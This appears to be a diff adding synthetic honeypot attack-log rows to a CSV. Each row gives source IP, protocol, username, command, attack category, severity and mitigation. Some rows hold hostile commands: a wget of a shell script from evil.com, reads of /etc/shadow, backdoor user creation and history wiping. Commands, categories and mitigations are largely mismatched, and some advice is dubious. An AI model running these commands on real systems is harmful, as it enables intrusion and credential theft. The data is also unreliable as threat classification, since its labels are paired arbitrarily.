+2026-03-20 14:54:56,91.108.4.10,SSH,admin,ps aux,Privilege Escalation,HIGH,Audit sudoers. Use least-privilege accounts.,Yes,25,f16f7ec7
+2026-03-20 14:52:58,203.0.113.42,FTP,oracle,whoami,Data Exfiltration,HIGH,Enable DLP rules. Log all file transfers.,No,7,bd307095
+2026-03-20 14:44:55,162.247.74.7,FTP,postgres,whoami,Malware / Download,HIGH,Block outbound port 80/443 for server processes.,Yes,22,aa70803e
+2026-03-20 14:40:51,91.108.4.10,FTP,user,pwd,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,15,368aa8c8
+2026-03-20 14:27:44,203.0.113.42,FTP,oracle,ls,Data Exfiltration,LOW,Enable DLP rules. Log all file transfers.,Yes,27,3ab65b73
+2026-03-20 13:00:10,5.188.62.55,FTP,oracle,ps aux,Malware / Download,HIGH,Block outbound port 80/443 for server processes.,Yes,24,e0838299
+2026-03-20 12:55:39,194.165.16.11,HTTP,ubuntu,cat /etc/shadow,Lateral Movement,HIGH,Segment network. Disable SSH agent forwarding.,Yes,16,b8eb8bd4
+2026-03-20 12:33:26,203.0.113.42,SSH,deploy,whoami,Persistence,LOW,"Monitor /etc/cron*, new users, authorized_keys.",No,16,7e179e3c
+2026-03-20 12:32:46,91.108.4.10,SSH,postgres,crontab -e,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,Yes,26,440d57d7
+2026-03-20 12:22:08,103.21.244.0,FTP,ubuntu,whoami,Persistence,HIGH,"Monitor /etc/cron*, new users, authorized_keys.",Yes,28,c4042e64
+2026-03-20 11:28:13,203.0.113.42,HTTP,deploy,pwd,Reconnaissance,HIGH,Restrict /proc access with hidepid=2.,Yes,17,2fe7ecc4
+2026-03-20 11:03:47,5.188.62.55,FTP,pi,whoami,Log Tampering,MEDIUM,Use remote syslog. Set chattr +i on log files.,No,13,be13bdcf
+2026-03-20 10:59:58,194.165.16.11,SSH,guest,cat /etc/passwd,Data Exfiltration,MEDIUM,Enable DLP rules. Log all file transfers.,Yes,10,f9a32477
+2026-03-20 10:44:55,199.87.154.255,HTTP,admin,whoami,Reconnaissance,HIGH,Restrict /proc access with hidepid=2.,No,13,79f685f4
+2026-03-20 10:31:26,103.21.244.0,FTP,administrator,ls,Persistence,HIGH,"Monitor /etc/cron*, new users, authorized_keys.",No,25,f2c3432f
+2026-03-20 10:29:44,45.33.32.156,FTP,user,ls -la,Privilege Escalation,HIGH,Audit sudoers. Use least-privilege accounts.,No,16,99e96056
+2026-03-20 09:47:13,194.165.16.11,FTP,postgres,netstat,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,No,17,591c62a7
+2026-03-20 09:20:49,77.83.142.33,SSH,test,cat /etc/shadow,Lateral Movement,LOW,Segment network. Disable SSH agent forwarding.,Yes,21,c2cc8d39
+2026-03-20 09:11:47,198.51.100.7,FTP,pi,netstat,Lateral Movement,HIGH,Segment network. Disable SSH agent forwarding.,No,10,7c3b66c2
+2026-03-20 09:06:46,45.33.32.156,FTP,pi,useradd -m hacker,Persistence,HIGH,"Monitor /etc/cron*, new users, authorized_keys.",Yes,26,73d0ec5b
+2026-03-20 08:38:52,45.33.32.156,FTP,guest,ls -la,Data Exfiltration,HIGH,Enable DLP rules. Log all file transfers.,Yes,10,5c3e7d55
+2026-03-20 08:13:33,194.165.16.11,HTTP,pi,ls,Data Exfiltration,HIGH,Enable DLP rules. Log all file transfers.,Yes,27,8aadfac8
+2026-03-20 07:59:57,5.188.62.55,FTP,pi,whoami,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,Yes,10,449a8764
+2026-03-20 07:17:26,45.33.32.156,HTTP,administrator,ifconfig,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,No,11,8628badc
+2026-03-20 07:00:46,162.247.74.7,HTTP,deploy,id,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,27,00c9e2cf
+2026-03-20 07:00:35,45.33.32.156,HTTP,postgres,id,Data Exfiltration,MEDIUM,Enable DLP rules. Log all file transfers.,Yes,6,09fd65d9
+2026-03-20 06:17:05,77.83.142.33,SSH,pi,ifconfig,Privilege Escalation,HIGH,Audit sudoers. Use least-privilege accounts.,No,28,dc3aca80
+2026-03-20 05:33:51,185.220.101.5,FTP,admin,useradd -m hacker,Persistence,MEDIUM,"Monitor /etc/cron*, new users, authorized_keys.",No,9,065fdaf5
+2026-03-20 05:22:07,199.87.154.255,FTP,root,ifconfig,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,No,7,a594bb33
+2026-03-20 05:04:41,91.108.4.10,FTP,oracle,netstat,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,15,49916215
+2026-03-20 04:54:15,91.108.4.10,FTP,admin,ls -la,Data Exfiltration,MEDIUM,Enable DLP rules. Log all file transfers.,Yes,29,bac3c98e
+2026-03-20 03:32:20,194.165.16.11,SSH,ubuntu,ifconfig,Data Exfiltration,LOW,Enable DLP rules. Log all file transfers.,Yes,10,e7ef303c
+2026-03-20 03:23:01,162.247.74.7,FTP,administrator,cat /etc/passwd,Reconnaissance,MEDIUM,Restrict /proc access with hidepid=2.,No,20,9e9a0363
+2026-03-20 03:19:43,203.0.113.42,SSH,postgres,ls,Log Tampering,MEDIUM,Use remote syslog. Set chattr +i on log files.,Yes,17,e870b1c9
+2026-03-20 03:02:20,185.220.101.5,FTP,user,uname -a,Data Exfiltration,LOW,Enable DLP rules. Log all file transfers.,Yes,23,eb496906
+2026-03-20 02:49:51,194.165.16.11,SSH,oracle,pwd,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,No,14,35eed39b
+2026-03-20 02:48:16,203.0.113.42,SSH,user,ls,Reconnaissance,MEDIUM,Restrict /proc access with hidepid=2.,Yes,30,c17f866e
+2026-03-20 02:44:10,45.33.32.156,HTTP,administrator,wget http://evil.com/shell.sh,Malware / Download,HIGH,Block outbound port 80/443 for server processes.,Yes,29,b9e976ef
+2026-03-20 02:26:35,194.165.16.11,HTTP,ubuntu,cat /etc/shadow,Persistence,LOW,"Monitor /etc/cron*, new users, authorized_keys.",No,16,de9b8372
+2026-03-20 02:01:02,162.247.74.7,HTTP,deploy,pwd,Data Exfiltration,HIGH,Enable DLP rules. Log all file transfers.,No,23,40ea09c3
+2026-03-20 01:49:20,45.33.32.156,FTP,postgres,ls,Reconnaissance,LOW,Restrict /proc access with hidepid=2.,Yes,8,ce28e810
+2026-03-20 01:37:50,185.220.101.5,SSH,deploy,ps aux,Persistence,HIGH,"Monitor /etc/cron*, new users, authorized_keys.",Yes,8,0e0ee77a
+2026-03-20 00:46:36,103.21.244.0,SSH,administrator,ifconfig,Log Tampering,MEDIUM,Use remote syslog. Set chattr +i on log files.,Yes,29,b0278d12
+2026-03-20 00:39:24,91.108.4.10,FTP,guest,useradd -m hacker,Malware / Download,MEDIUM,Block outbound port 80/443 for server processes.,Yes,9,bd458ec1
+2026-03-20 00:35:25,171.25.193.25,SSH,test,ifconfig,Persistence,LOW,"Monitor /etc/cron*, new users, authorized_keys.",No,15,803ae8db
+2026-03-20 00:27:12,171.25.193.25,HTTP,admin,whoami,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,11,157fdd37
+2026-03-20 00:22:15,198.51.100.7,FTP,test,useradd -m hacker,Malware / Download,HIGH,Block outbound port 80/443 for server processes.,Yes,5,d546aa98
+2026-03-19 23:29:15,171.25.193.25,HTTP,root,cat /etc/shadow,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,23,6f15777b
+2026-03-19 23:23:45,103.21.244.0,FTP,user,uname -a,Reconnaissance,LOW,Restrict /proc access with hidepid=2.,No,16,f6835253
+2026-03-19 23:03:17,5.188.62.55,FTP,deploy,whoami,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,Yes,28,5b5adfe7
+2026-03-19 22:36:21,91.108.4.10,FTP,guest,netstat,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,15,5bc5efc5
+2026-03-19 22:34:18,198.51.100.7,FTP,postgres,ls -la,Lateral Movement,HIGH,Segment network. Disable SSH agent forwarding.,No,17,8c219292
+2026-03-19 22:07:25,199.87.154.255,HTTP,user,wget http://evil.com/shell.sh,Lateral Movement,HIGH,Segment network. Disable SSH agent forwarding.,Yes,13,3e487a24
+2026-03-19 22:01:55,171.25.193.25,FTP,deploy,id,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,No,27,52baa366
+2026-03-19 21:46:11,162.247.74.7,HTTP,guest,whoami,Data Exfiltration,MEDIUM,Enable DLP rules. Log all file transfers.,Yes,6,a6f47a51
+2026-03-19 21:18:07,103.21.244.0,SSH,administrator,ps aux,Data Exfiltration,MEDIUM,Enable DLP rules. Log all file transfers.,Yes,24,5489fdc7
+2026-03-19 21:08:05,198.51.100.7,HTTP,admin,uname -a,Reconnaissance,HIGH,Restrict /proc access with hidepid=2.,Yes,24,dd51e07a
+2026-03-19 20:25:45,77.83.142.33,FTP,admin,pwd,Log Tampering,LOW,Use remote syslog. Set chattr +i on log files.,Yes,5,483555c4
+2026-03-19 20:14:47,198.51.100.7,FTP,root,whoami,Data Exfiltration,LOW,Enable DLP rules. Log all file transfers.,Yes,19,c5a298d8
+2026-03-19 20:05:00,5.188.62.55,SSH,administrator,useradd -m hacker,Malware / Download,HIGH,Block outbound port 80/443 for server processes.,No,20,2eaf011f
+2026-03-19 19:50:42,199.87.154.255,FTP,admin,whoami,Persistence,HIGH,"Monitor /etc/cron*, new users, authorized_keys.",No,25,c37c9fc5
+2026-03-19 19:44:13,171.25.193.25,HTTP,ubuntu,history -c,Persistence,MEDIUM,"Monitor /etc/cron*, new users, authorized_keys.",No,11,d378f611
+2026-03-19 18:43:31,203.0.113.42,SSH,admin,cat /etc/shadow,Privilege Escalation,HIGH,Audit sudoers. Use least-privilege accounts.,No,6,13358dd5
+2026-03-19 18:08:16,198.51.100.7,FTP,pi,whoami,Credential Access,HIGH,Set /etc/shadow chmod 000. Enable PAM lockout.,No,5,28f10e5c
+2026-03-19 18:00:23,194.165.16.11,HTTP,guest,ls,Privilege Escalation,HIGH,Audit sudoers. Use least-privilege accounts.,Yes,24,a796b23e
+2026-03-19 17:53:57,103.21.244.0,SSH,admin,uname -a,Reconnaissance,HIGH,Restrict /proc access with hidepid=2.,No,14,e295d066
+2026-03-19 17:46:41,203.0.113.42,HTTP,guest,crontab -e,Reconnaissance,LOW,Restrict /proc access with hidepid=2.,No,22,1981c573
+2026-03-19 17:45:46,171.25.193.25,HTTP,administrator,id,Log Tampering,HIGH,Use remote syslog. Set chattr +i on log files.,Yes,27,1e88de0a
+2026-03-19 17:31:45,194.165.16.11,HTTP,administrator,history -c,Malware / Download,HIGH,Block outbound port 80/443 for server processes.,No,14,a3ce4a5b
+2026-03-19 17:08:48,185.220.101.5,SSH,test,wget http://evil.com/shell.sh,Reconnaissance,LOW,Restrict /proc access with hidepid=2.,Yes,20,a2090aa4
